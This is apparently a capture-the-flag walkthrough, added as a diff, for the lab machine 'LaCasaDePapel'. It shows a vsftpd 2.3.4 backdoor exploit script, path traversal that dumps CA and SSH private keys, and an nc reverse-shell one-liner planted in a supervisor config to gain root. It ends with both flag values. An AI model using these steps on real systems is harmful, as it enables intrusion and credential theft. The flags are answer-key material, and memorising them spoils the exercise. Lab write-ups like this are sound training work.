@@ -1,0 +1,358 @@
+-------------
+LaCasaDePapel
+-------------
+
+
+sudo nmap 10.129.2.79 -p- -sCVS --min-rate 3000
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-12 06:06 EST
+Nmap scan report for 10.129.2.79
+Host is up (0.0081s latency).
+Not shown: 65530 closed tcp ports (reset)
+PORT     STATE    SERVICE  VERSION
+21/tcp   open     ftp      vsftpd 2.3.4
+22/tcp   open     ssh      OpenSSH 7.9 (protocol 2.0)
+| ssh-hostkey:
+|   2048 03:e1:c2:c9:79:1c:a6:6b:51:34:8d:7a:c3:c7:c8:50 (RSA)
+|   256 41:e4:95:a3:39:0b:25:f9:da:de:be:6a:dc:59:48:6d (ECDSA)
+|_  256 30:0b:c6:66:2b:8f:5e:4f:26:28:75:0e:f5:b1:71:e4 (ED25519)
+80/tcp   open     http     Node.js (Express middleware)
+|_http-title: La Casa De Papel
+443/tcp  open     ssl/http Node.js Express framework
+| tls-alpn:
+|_  http/1.1
+| ssl-cert: Subject: commonName=lacasadepapel.htb/organizationName=La Casa De Papel
+| Not valid before: 2019-01-27T08:35:30
+|_Not valid after:  2029-01-24T08:35:30
+| http-auth:
+| HTTP/1.1 401 Unauthorized\x0D
+|_  Server returned status 401 but no WWW-Authenticate header.
+| tls-nextprotoneg:
+|   http/1.1
+|_  http/1.0
+|_ssl-date: TLS randomness does not represent time
+|_http-title: La Casa De Papel
+6200/tcp filtered lm-x
+Service Info: OS: Unix
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 41.91 seconds
+----------------------------------------------------------------------------------------------------
+
+echo 10.129.2.79 lacasadepapel.htb | sudo tee -a /etc/hosts
+----------------------------------------------------------------------------------------------------
+
+Use it from official writeup:
+
+
+import socket
+import os
+import time
+
+
+def exploit (ip, port):
+    user = "USER :)\n"
+    password = "PASS HTBPass\n"
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    sock.connect((ip, port))
+
+    sock.send(user.encode('utf-8'))
+    sock.send(password.encode('utf-8'))
+
+    time.sleep(2)
+    sock.close()
+
+    os.system("rlwrap nc 10.129.2.79 6200 -v")
+
+exploit(ip="10.129.2.79", port=21)
+----------------------------------------------------------------------------------------------------
+
+python3 exp.py
+
+Connection to 10.129.2.79 6200 port [tcp/*] succeeded!
+Psy Shell v0.9.9 (PHP 7.2.10 — cli) by Justin Hileman
+print_r(scandir( "/" ))
+Array
+(
+    [0] => .
+    [1] => ..
+    [2] => .DS_Store
+    [3] => ._.DS_Store
+    [4] => bin
+    [5] => boot
+    [6] => dev
+    [7] => etc
+    [8] => home
+    [9] => lib
+    [10] => lost+found
+    [11] => media
+    [12] => mnt
+    [13] => opt
+    [14] => proc
+    [15] => root
+    [16] => run
+    [17] => sbin
+    [18] => srv
+    [19] => swap
+    [20] => sys
+    [21] => tmp
+    [22] => usr
+    [23] => var
+)
+=> true
+----------------------------------------------------------------------------------------------------
+
+echo file_get_contents( "/etc/passwd" )
+
+root:x:0:0:root:/root:/bin/ash
+...
+dali:x:1000:1000:dali,,,:/home/dali:/usr/bin/psysh
+berlin:x:1001:1001:berlin,,,:/home/berlin:/bin/ash
+professor:x:1002:1002:professor,,,:/home/professor:/bin/ash
+...
+----------------------------------------------------------------------------------------------------
+
+Array
+(
+    [0] => .
+    [1] => ..
+    [2] => berlin
+    [3] => dali
+    [4] => nairobi
+    [5] => oslo
+    [6] => professor
+)
+=> true
+----------------------------------------------------------------------------------------------------
+
+print_r(scandir("/home/nairobi"))
+Array
+(
+    [0] => .
+    [1] => ..
+    [2] => ca.key
+    [3] => download.jade
+    [4] => error.jade
+    [5] => index.jade
+    [6] => node_modules
+    [7] => server.js
+    [8] => static
+)
+=> true
+print_r(scandir("/home/proffesor"))
+PHP Warning:  scandir(/home/proffesor): failed to open dir: No such file or directory in phar://eval()'d code on line 1
+print_r(scandir("/home/berlin"))
+Array
+(
+    [0] => .
+    [1] => ..
+    [2] => .ash_history
+    [3] => .ssh
+    [4] => downloads
+    [5] => node_modules
+    [6] => server.js
+    [7] => user.txt
+)
+=> true
+print_r(scandir("/home/professor"))
+Array
+(
+    [0] => .
+    [1] => ..
+    [2] => .ash_history
+    [3] => .ssh
+    [4] => memcached.ini
+    [5] => memcached.js
+    [6] => node_modules
+)
+=> true
+print_r(scandir("/home/dali"))
+Array
+(
+    [0] => .
+    [1] => ..
+    [2] => .ash_history
+    [3] => .config
+    [4] => .qmail-default
+    [5] => .ssh
+    [6] => server.js
+)
+=> true
+----------------------------------------------------------------------------------------------------
+
+echo file_get_contents("/home/nairobi/ca.key")
+-----BEGIN PRIVATE KEY-----
+MIIEvgIBADANBgkqhkiG9w0BAQEFAASCBKgwggSkAgEAAoIBAQDPczpU3s4Pmwdb
+7MJsi//m8mm5rEkXcDmratVAk2pTWwWxudo/FFsWAC1zyFV4w2KLacIU7w8Yaz0/
+2m+jLx7wNH2SwFBjJeo5lnz+ux3HB+NhWC/5rdRsk07h71J3dvwYv7hcjPNKLcRl
+uXt2Ww6GXj4oHhwziE2ETkHgrxQp7jB8pL96SDIJFNEQ1Wqp3eLNnPPbfbLLMW8M
+YQ4UlXOaGUdXKmqx9L2spRURI8dzNoRCV3eS6lWu3+YGrC4p732yW5DM5Go7XEyp
+s2BvnlkPrq9AFKQ3Y/AF6JE8FE1d+daVrcaRpu6Sm73FH2j6Xu63Xc9d1D989+Us
+PCe7nAxnAgMBAAECggEAagfyQ5jR58YMX97GjSaNeKRkh4NYpIM25renIed3C/3V
+Dj75Hw6vc7JJiQlXLm9nOeynR33c0FVXrABg2R5niMy7djuXmuWxLxgM8UIAeU89
+1+50LwC7N3efdPmWw/rr5VZwy9U7MKnt3TSNtzPZW7JlwKmLLoe3Xy2EnGvAOaFZ
+/CAhn5+pxKVw5c2e1Syj9K23/BW6l3rQHBixq9Ir4/QCoDGEbZL17InuVyUQcrb+
+q0rLBKoXObe5esfBjQGHOdHnKPlLYyZCREQ8hclLMWlzgDLvA/8pxHMxkOW8k3Mr
+uaug9prjnu6nJ3v1ul42NqLgARMMmHejUPry/d4oYQKBgQDzB/gDfr1R5a2phBVd
+I0wlpDHVpi+K1JMZkayRVHh+sCg2NAIQgapvdrdxfNOmhP9+k3ue3BhfUweIL9Og
+7MrBhZIRJJMT4yx/2lIeiA1+oEwNdYlJKtlGOFE+T1npgCCGD4hpB+nXTu9Xw2bE
+G3uK1h6Vm12IyrRMgl/OAAZwEQKBgQDahTByV3DpOwBWC3Vfk6wqZKxLrMBxtDmn
+sqBjrd8pbpXRqj6zqIydjwSJaTLeY6Fq9XysI8U9C6U6sAkd+0PG6uhxdW4++mDH
+CTbdwePMFbQb7aKiDFGTZ+xuL0qvHuFx3o0pH8jT91C75E30FRjGquxv+75hMi6Y
+sm7+mvMs9wKBgQCLJ3Pt5GLYgs818cgdxTkzkFlsgLRWJLN5f3y01g4MVCciKhNI
+ikYhfnM5CwVRInP8cMvmwRU/d5Ynd2MQkKTju+xP3oZMa9Yt+r7sdnBrobMKPdN2
+zo8L8vEp4VuVJGT6/efYY8yUGMFYmiy8exP5AfMPLJ+Y1J/58uiSVldZUQKBgBM/
+ukXIOBUDcoMh3UP/ESJm3dqIrCcX9iA0lvZQ4aCXsjDW61EOHtzeNUsZbjay1gxC
+9amAOSaoePSTfyoZ8R17oeAktQJtMcs2n5OnObbHjqcLJtFZfnIarHQETHLiqH9M
+WGjv+NPbLExwzwEaPqV5dvxiU6HiNsKSrT5WTed/AoGBAJ11zeAXtmZeuQ95eFbM
+7b75PUQYxXRrVNluzvwdHmZEnQsKucXJ6uZG9skiqDlslhYmdaOOmQajW3yS4TsR
+aRklful5+Z60JV/5t2Wt9gyHYZ6SYMzApUanVXaWCCNVoeq+yvzId0st2DRl83Vc
+53udBEzjt3WPqYGkkDknVhjD
+-----END PRIVATE KEY-----
+----------------------------------------------------------------------------------------------------
+
+https://lacasadepapel.htb/
+
+The certificate is not trusted because it is self-signed.
+
+HTTP Strict Transport Security: false
+HTTP Public Key Pinning: false
+
+Certificate chain:
+
+-----BEGIN CERTIFICATE-----
+MIIC6jCCAdICCQDISiE8M6B29jANBgkqhkiG9w0BAQsFADA3MRowGAYDVQQDDBFs
+YWNhc2FkZXBhcGVsLmh0YjEZMBcGA1UECgwQTGEgQ2FzYSBEZSBQYXBlbDAeFw0x
+OTAxMjcwODM1MzBaFw0yOTAxMjQwODM1MzBaMDcxGjAYBgNVBAMMEWxhY2FzYWRl
+cGFwZWwuaHRiMRkwFwYDVQQKDBBMYSBDYXNhIERlIFBhcGVsMIIBIjANBgkqhkiG
+9w0BAQEFAAOCAQ8AMIIBCgKCAQEAz3M6VN7OD5sHW+zCbIv/5vJpuaxJF3A5q2rV
+QJNqU1sFsbnaPxRbFgAtc8hVeMNii2nCFO8PGGs9P9pvoy8e8DR9ksBQYyXqOZZ8
+/rsdxwfjYVgv+a3UbJNO4e9Sd3b8GL+4XIzzSi3EZbl7dlsOhl4+KB4cM4hNhE5B
+4K8UKe4wfKS/ekgyCRTRENVqqd3izZzz232yyzFvDGEOFJVzmhlHVypqsfS9rKUV
+ESPHczaEQld3kupVrt/mBqwuKe99sluQzORqO1xMqbNgb55ZD66vQBSkN2PwBeiR
+PBRNXfnWla3Gkabukpu9xR9o+l7ut13PXdQ/fPflLDwnu5wMZwIDAQABMA0GCSqG
+SIb3DQEBCwUAA4IBAQCuo8yzORz4pby9tF1CK/4cZKDYcGT/wpa1v6lmD5CPuS+C
+hXXBjK0gPRAPhpF95DO7ilyJbfIc2xIRh1cgX6L0ui/SyxaKHgmEE8ewQea/eKu6
+vmgh3JkChYqvVwk7HRWaSaFzOiWMKUU8mB/7L95+mNU7DVVUYB9vaPSqxqfX6ywx
+BoJEm7yf7QlJTH3FSzfew1pgMyPxx0cAb5ctjQTLbUj1rcE9PgcSki/j9WyJltkI
+EqSngyuJEu3qYGoM0O5gtX13jszgJP+dA3vZ1wqFjKlWs2l89pb/hwRR2raqDwli
+MgnURkjwvR1kalXCvx9cST6nCkxF2TxlmRpyNXy4
+-----END CERTIFICATE-----
+----------------------------------------------------------------------------------------------------
+
+openssl req -new -x509 -days 365 -key ca.key -out ca.pem
+You are about to be asked to enter information that will be incorporated
+into your certificate request.
+What you are about to enter is what is called a Distinguished Name or a DN.
+There are quite a few fields but you can leave some blank
+For some fields there will be a default value,
+If you enter '.', the field will be left blank.
+-----
+Country Name (2 letter code) [AU]:
+State or Province Name (full name) [Some-State]:
+Locality Name (eg, city) []:
+Organization Name (eg, company) [Internet Widgits Pty Ltd]:
+Organizational Unit Name (eg, section) []:
+Common Name (e.g. server FQDN or YOUR name) []:
+Email Address []:
+----------------------------------------------------------------------------------------------------
+create cert and import it to Firefox
+...
+openssl pkcs12 -export -out cert.p12 -in ca.pem -inkey ca.key
+...
+----------------------------------------------------------------------------------------------------
+
+echo -n '../.ssh/id_rsa' | base64
+
+Li4vLnNzaC9pZF9yc2E=
+----------------------------------------------------------------------------------------------------
+
+curl -k https://lacasadepapel.htb/file/Li4vLnNzaC9pZF9yc2E=
+
+-----BEGIN OPENSSH PRIVATE KEY-----
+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
+-----END OPENSSH PRIVATE KEY-----
+----------------------------------------------------------------------------------------------------
+
+cat memcached.ini
+
+[program:memcached]
+command = sudo -u nobody /usr/bin/node /home/professor/memcached.js
+----------------------------------------------------------------------------------------------------
+
+cd /tmp
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.85 4444 > /tmp/f' >> shell.sh
+chmod +x shell.sh
+----------------------------------------------------------------------------------------------------
+
+vi memcacked.ini
+
+[program:memcached]
+command = sudo -c /tmp/shell.sh
+----------------------------------------------------------------------------------------------------
+
+nc -lvnp 4444
+Listening on 0.0.0.0 4444
+
+id
+Connection received on 10.129.2.79 38227
+/bin/sh: can't access tty; job control turned off
+/ # / # uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)
+/ # whoami
+root
+----------------------------------------------------------------------------------------------------
+
+/home # find . -type f -name user.txt
+./berlin/user.txt
+/home # cat ./berlin/user.txt
+001daccfe86089b972e3ea566395aa7f
+----------------------------------------------------------------------------------------------------
+
+/home # cat /root/root.txt
+9ec3d129ee95abc4589f465f1b523eff
+----------------------------------------------------------------------------------------------------
